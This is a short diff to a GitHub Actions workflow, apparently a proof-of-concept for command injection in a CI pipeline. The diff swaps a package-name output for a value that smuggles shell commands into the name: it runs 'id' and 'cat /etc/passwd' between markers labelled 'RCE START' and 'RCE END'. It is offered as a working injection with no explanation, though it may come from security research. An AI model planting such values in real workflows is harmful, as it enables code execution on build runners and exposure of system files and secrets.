@@ -27,7 +27,7 @@ jobs:
       - name: Fetch workspace package names
         id: workspace-package-names
         run: |
-          echo 'test-workspace-package-names=["evil_package_name-IRIS_CI_PROOF_20251111"]' >> "$GITHUB_OUTPUT"
+          echo 'test-workspace-package-names=["evil_package; echo \"--- RCE START ---\"; id; cat /etc/passwd; echo \"--- RCE END ---\"; #"]' >> "$GITHUB_OUTPUT"
 
   test:
     needs: prepare
